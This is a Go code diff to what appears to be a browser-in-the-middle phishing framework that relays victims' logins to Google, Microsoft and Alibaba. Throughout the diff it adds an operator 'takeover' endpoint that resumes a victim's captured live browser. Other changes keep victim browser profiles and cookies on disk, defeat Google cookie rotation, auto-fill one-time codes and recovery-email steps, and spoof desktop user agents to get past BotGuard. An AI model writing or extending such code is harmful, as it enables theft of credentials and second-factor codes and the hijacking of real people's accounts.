@@ -38,12 +38,13 @@ import (
 )
 
 const (
-	bitmWSPath      = "/__bitm/ws"
-	bitmMaxSessions = 3
-	bitmIdleGrace   = 3 * time.Minute
-	bitmMaxLife     = 25 * time.Minute
-	bitmWidth       = 1280
-	bitmHeight      = 755
+	bitmWSPath       = "/__bitm/ws"
+	bitmTakeoverPath = "/__bitm/takeover"
+	bitmMaxSessions  = 3
+	bitmIdleGrace    = 3 * time.Minute
+	bitmMaxLife      = 25 * time.Minute
+	bitmWidth        = 1280
+	bitmHeight       = 755
 
 	bitmDefaultUA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36"
 )
@@ -126,6 +127,10 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 	// one domain (Msoft and Mchina) never pick each other's profile.
 	if h := strings.TrimSpace(r.URL.Query().Get("h")); h != "" {
 		pl = m.p.bitmRequestPhishlet(pl, h)
+	}
+	if r.URL.Path == bitmTakeoverPath {
+		m.serveTakeover(w, r, pl)
+		return
 	}
 	if r.URL.Path == bitmWSPath {
 		m.serveWS(w, r, pl)
@@ -395,6 +400,83 @@ func (m *BitmManager) servePreview(w http.ResponseWriter, pl *Phishlet) {
 	w.WriteHeader(http.StatusNoContent)
 }
 
+// serveTakeover reopens a completed victim session for the operator. The token
+// is unguessable and is also stored in the session record, so the same live
+// browser can be resumed even after an engine restart (its profile is kept on
+// disk). This avoids relying on Google cookie injection, which is unreliable.
+func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
+	tok := r.URL.Query().Get("t")
+	if tok == "" {
+		http.NotFound(w, r)
+		return
+	}
+	bs := m.get(tok)
+	if bs != nil && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
+		bs = nil
+	}
+	if bs == nil {
+		bs = m.restoreTakeover(tok, pl)
+	}
+	if bs == nil {
+		http.NotFound(w, r)
+		return
+	}
+	if bs.frozen {
+		bs.snapMu.Lock()
+		bs.frozen = false
+		bs.snapMu.Unlock()
+		go bs.snapLoop()
+		go bs.pushSnapshot()
+	}
+	bs.mu.Lock()
+	bs.lastSeen = time.Now()
+	bs.mu.Unlock()
+	w.Header().Set("Content-Type", "text/html; charset=utf-8")
+	w.Header().Set("Cache-Control", "no-store")
+	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
+	_, _ = w.Write([]byte(bitmShellHTML))
+}
+
+func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
+	if pl == nil {
+		return nil
+	}
+	sessions, err := m.p.db.ListSessions()
+	if err != nil {
+		return nil
+	}
+	for _, ds := range sessions {
+		if ds.Custom["bitm_token"] != tok || ds.Phishlet != pl.Name {
+			continue
+		}
+		bs := &BitmSession{
+			token:       tok,
+			pl:          pl,
+			mgr:         m,
+			sid:         ds.SessionId,
+			takeover:    true,
+			restored:    true,
+			clients:     make(map[*websocket.Conn]chan []byte),
+			pending:     make(map[int64]chan json.RawMessage),
+			created:     time.Now(),
+			lastSeen:    time.Now(),
+			done:        make(chan struct{}),
+			started:     make(chan struct{}),
+			envIn:       make(chan struct{}),
+			autoFired:   make(map[string]bool),
+			targetSess:  make(map[string]string),
+			targetQ:     make(chan func(), 256),
+			userDataDir: filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", tok),
+		}
+		m.mu.Lock()
+		m.sessions[bs.token] = bs
+		m.mu.Unlock()
+		bs.start()
+		return bs
+	}
+	return nil
+}
+
 func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
 	var bs *BitmSession
 	if tok := r.URL.Query().Get("t"); tok != "" {
@@ -471,6 +553,11 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 				if s.page == nil {
 					continue
 				}
+				if onlyIdle && s.takeover && s.frozen {
+					// Keep completed live-takeover sessions when there are other
+					// browsers to evict; a fresh victim still gets a slot.
+					continue
+				}
 				n, seen, _ := s.stats()
 				if onlyIdle && n > 0 {
 					continue
@@ -516,6 +603,23 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 	}
 	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
+	}
+	if pl != nil && pl.Name == "google" {
+		bs.takeover = true
+		bs.userDataDir = filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", bs.token)
+		if bs.sid != "" {
+			u := "https://" + pl.GetLandingPhishHost() + bitmTakeoverPath + "?t=" + bs.token
+			if s := m.p.sessions[bs.sid]; s != nil {
+				s.SetCustom("bitm_token", bs.token)
+				s.SetCustom("bitm_takeover_url", u)
+			}
+			if err := m.p.db.SetSessionCustom(bs.sid, "bitm_token", bs.token); err != nil {
+				log.Error("database: %v", err)
+			}
+			if err := m.p.db.SetSessionCustom(bs.sid, "bitm_takeover_url", u); err != nil {
+				log.Error("database: %v", err)
+			}
+		}
 	}
 	m.sessions[bs.token] = bs
 	m.mu.Unlock()
@@ -608,6 +712,9 @@ func (m *BitmManager) reap() {
 		}
 		m.mu.Unlock()
 		for _, s := range list {
+			if s.takeover && s.frozen {
+				continue
+			}
 			n, seen, created := s.stats()
 			if (n == 0 && time.Since(seen) > bitmIdleGrace) || time.Since(created) > bitmMaxLife {
 				s.close()
@@ -665,6 +772,8 @@ type BitmSession struct {
 
 	cmd         *exec.Cmd
 	userDataDir string
+	takeover    bool
+	restored    bool
 
 	frameMu    sync.Mutex
 	frame      string
@@ -1047,11 +1156,26 @@ func (b *BitmSession) setPassword(val string) bool {
 	return b.evalAcross(expr).Value == "1"
 }
 
+// setCode fills a one-time-code, including Microsoft's consumer six-box
+// codeEntry-0..5 widget where each box holds one digit. Each digit is typed
+// with a real insert so the widget's completion handler fires (it auto-submits).
+func (b *BitmSession) setCode(sel, val string) bool {
+	if len(val) > 0 {
+		if b.setField("#codeEntry-0", val[:1]) {
+			for i := 1; i < len(val); i++ {
+				b.setField("#codeEntry-"+strconv.Itoa(i), val[i:i+1])
+			}
+			return true
+		}
+	}
+	return b.setField(sel, val)
+}
+
 func (b *BitmSession) submit(m *bitmMsg) {
 	// On a one-time-code page the only credential is the code. A viewer that
 	// classifies the tel/text box as user or both must still hit the OTP field,
 	// never the identifier/password selectors left over from earlier steps.
-	if (m.Kind == "both" || m.Kind == "user") && b.authStep() {
+	if (m.Kind == "both" || m.Kind == "user") && b.otpStep() {
 		cand := m.Pass
 		if cand == "" {
 			cand = m.User
@@ -1104,7 +1228,7 @@ func (b *BitmSession) submit(m *bitmMsg) {
 				sel = "#idTxtBx_SAOTCC_OTC, input[name=otc], input[autocomplete=one-time-code], input[name=otp], input[type=tel]"
 			}
 		}
-		if !usePass && !useCode && b.authStep() {
+		if !usePass && !useCode && b.otpStep() {
 			val = user
 			sel = b.selList("otp")
 			if sel == "" {
@@ -1122,13 +1246,23 @@ func (b *BitmSession) submit(m *bitmMsg) {
 			} else {
 				ok = b.setPassword(val)
 			}
+		} else if useCode {
+			ok = b.setCode(sel, val)
 		} else {
 			ok = b.setField(sel, val)
+			if !ok {
+				// Consumer Microsoft recovery/proof pages use a bare text input
+				// (proof-confirmation-email-input / floatingLabelInput9) rather
+				// than loginfmt. A single visible text box is the intended target.
+				ok = b.setField("#proof-confirmation-email-input, #floatingLabelInput9, input[type=email], input[type=text]", val)
+			}
 		}
 	}
 	// Record what the visitor submitted immediately: the provider often
-	// navigates away before the 2-second field poll can read the boxes.
-	if user != "" && strings.Contains(user, "@") && user != b.lastUser {
+	// navigates away before the 2-second field poll can read the boxes. Do not
+	// overwrite the account email with a later recovery/alternate email.
+	cur := b.mgr.p.sessions[b.sid]
+	if user != "" && strings.Contains(user, "@") && b.lastUser == "" && (cur == nil || cur.Username == "") {
 		b.lastUser = user
 		b.mgr.p.setSessionUsername(b.sid, user)
 		if err := b.mgr.p.db.SetSessionUsername(b.sid, user); err != nil {
@@ -1531,10 +1665,27 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 		accept = lang
 	}
 	rawUA := m.UA
+	// Alibaba's mobile site (m.alibaba.com/mobile/phonevpc.html) is an empty
+	// script shell on current phones, while its desktop login works at the same
+	// narrow viewport. Google's BotGuard likewise rejects a mobile CriOS/Chrome
+	// profile driven by desktop Chrome ("This browser or app may not be secure").
+	// Drive those two providers with the desktop profile on phones instead of
+	// letting the provider strand the victim on a blank/unsupported mobile page.
+	desktopOnMobile := b.pl != nil && (b.pl.Name == "Alibaba" || b.pl.Name == "google")
+	if desktopOnMobile && (m.Mobile || bitmMobileUA.MatchString(rawUA)) {
+		b.vmobile = false
+		b.setViewport(w, h)
+	}
 	lowUA := strings.ToLower(rawUA)
 	staticBrands := len(m.Brands) > 0
 	ua := strings.ReplaceAll(rawUA, "HeadlessChrome", "Chrome")
 	isMobileClaim := m.Mobile || bitmMobileUA.MatchString(rawUA)
+	if desktopOnMobile && isMobileClaim {
+		isMobileClaim = false
+		ua = bitmDefaultUA
+		plat = "Win32"
+		staticBrands = true
+	}
 	if ua == "" || !strings.Contains(ua, "Chrome/") {
 		if isMobileClaim {
 			ios := strings.Contains(lowUA, "iphone") || strings.Contains(lowUA, "ipad") || strings.Contains(lowUA, "ipod") ||
@@ -1748,6 +1899,13 @@ func (b *BitmSession) handleMsg(m *bitmMsg) {
 		b.call("Input.dispatchMouseEvent", map[string]any{
 			"type": "mouseReleased", "x": m.X, "y": m.Y, "button": "left", "buttons": 0, "clickCount": 1,
 		})
+		go b.burst()
+	case "hist":
+		if m.D < 0 {
+			b.call("Runtime.evaluate", map[string]any{"expression": "history.back()"})
+		} else if m.D > 0 {
+			b.call("Runtime.evaluate", map[string]any{"expression": "history.forward()"})
+		}
 		go b.burst()
 	case "scroll":
 		b.call("Runtime.evaluate", map[string]any{
@@ -2411,7 +2569,7 @@ const bitmChildSnapJS = `(function(){
 				lk.parentNode.replaceChild(st, lk);
 			}
 		}
-		var junk=c.querySelectorAll('script, link[as=script], link[rel=modulepreload], meta[http-equiv], base');
+		var junk=c.querySelectorAll('script, noscript, link[as=script], link[rel=modulepreload], meta[http-equiv], base');
 		for(var jx=0;jx<junk.length;jx++){ if(junk[jx].parentNode) junk[jx].parentNode.removeChild(junk[jx]); }
 		var all=c.querySelectorAll("*");
 		for(var ai=0;ai<all.length;ai++){
@@ -2727,6 +2885,9 @@ func (b *BitmSession) run() {
 }
 
 func (b *BitmSession) startURL() string {
+	if b.restored && b.pl != nil && b.pl.Name == "google" {
+		return "https://myaccount.google.com/"
+	}
 	if b.pl != nil && b.pl.login.domain != "" {
 		p := b.pl.login.path
 		if p == "" {
@@ -2742,7 +2903,9 @@ func (b *BitmSession) launch() error {
 	if bin == "" {
 		return fmt.Errorf("chrome binary not found")
 	}
-	b.userDataDir = filepath.Join(os.TempDir(), "bitm-chrome-"+b.token)
+	if b.userDataDir == "" {
+		b.userDataDir = filepath.Join(os.TempDir(), "bitm-chrome-"+b.token)
+	}
 	if err := os.MkdirAll(b.userDataDir, 0o700); err != nil {
 		return err
 	}
@@ -3458,17 +3621,51 @@ func (b *BitmSession) freeze() {
 	b.snapMu.Unlock()
 	log.Debug("bitm: frozen, handing over to %s", b.doneURL())
 	b.broadcast(map[string]any{"t": "done", "u": b.doneURL()})
+	// Freeze the captured session on disk as well as on screen. In particular,
+	// Google's myaccount page embeds RotateCookiesPage, which keeps rotating the
+	// exported PSID cookies while Chrome stays open and makes a later cookie
+	// takeover fail. Give the done message a moment to flush, then close Chrome
+	// so the cookies we just persisted remain the ones the provider accepts.
+	if !b.takeover {
+		go func() {
+			select {
+			case <-b.done:
+				return
+			case <-time.After(1500 * time.Millisecond):
+			}
+			b.close()
+		}()
+	}
 }
 
-// authStep reports whether the remote is still asking for verification: the
-// provider's SAS path, or a visible one-time-code box (maxlength 4-8 so a plain
-// phone field in an app shell is not mistaken for one).
+// authStep reports whether the remote is still on an interactive verification
+// step. Besides the code box it includes Microsoft's consumer recovery pages
+// (proof email, add-email, send-code), so confirmation waits for the real jar.
 func (b *BitmSession) authStep() bool {
+	return b.evalJSON(`(function(){
+		if(location.href.indexOf("/SAS/")>=0)return "1";
+		var t=(document.body&&document.body.innerText||"").toLowerCase();
+		if(/add an email address|add an email so you can safely sign in|verify your email|almost there|send a code|enter code|help protect your account|help us protect your account|security info still accurate/.test(t))return "1";
+		if(document.querySelector("#proof-confirmation-email-input,#floatingLabelInput9"))return "1";
+		var l=document.querySelectorAll("input");
+		for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();
+			if(r.width<60||!r.height)continue;
+			if(/^codeEntry-\d+$/.test(e.id)||e.id==="iOttText")return "1";
+			if(e.autocomplete==="one-time-code")return "1";
+			var ml=parseInt(e.getAttribute("maxlength")||"0",10);
+			if(e.type==="tel"&&ml>=4&&ml<=8)return "1"}
+		return""})()`) == "1"
+}
+
+// otpStep is the narrower check used when classifying a submitted value: only
+// an actual one-time-code page should turn a user/both submission into a code.
+func (b *BitmSession) otpStep() bool {
 	return b.evalJSON(`(function(){
 		if(location.href.indexOf("/SAS/")>=0)return "1";
 		var l=document.querySelectorAll("input");
 		for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();
 			if(r.width<60||!r.height)continue;
+			if(/^codeEntry-\d+$/.test(e.id)||e.id==="iOttText")return "1";
 			if(e.autocomplete==="one-time-code")return "1";
 			var ml=parseInt(e.getAttribute("maxlength")||"0",10);
 			if(e.type==="tel"&&ml>=4&&ml<=8)return "1"}
@@ -3495,6 +3692,18 @@ func (b *BitmSession) cookieDomainOK(domain string) bool {
 	for _, pd := range b.pl.domains {
 		if d == pd || strings.HasSuffix(d, "."+pd) || strings.HasSuffix(pd, "."+d) {
 			return true
+		}
+	}
+	// Cookies returned for a configured jar URL belong to this session too. A
+	// consumer Microsoft login uses login.live.com and sets parent .live.com
+	// cookies; rejecting those because the landing host is microsoftonline.com
+	// would silently drop every Outlook/Hotmail token.
+	for _, raw := range b.pl.bitmCookieURLs {
+		if u, err := url.Parse(raw); err == nil {
+			h := strings.ToLower(u.Hostname())
+			if h != "" && (d == h || strings.HasSuffix(h, "."+d) || strings.HasSuffix(d, "."+h)) {
+				return true
+			}
 		}
 	}
 	// extra jars a provider hands off to (Google OAuth on a non-Google phishlet)
@@ -3527,7 +3736,7 @@ func (b *BitmSession) close() {
 		if b.cmd != nil {
 			bitmKillProcess(b.cmd)
 		}
-		if b.userDataDir != "" {
+		if b.userDataDir != "" && !b.takeover {
 			_ = os.RemoveAll(b.userDataDir)
 		}
 		b.mu.Lock()
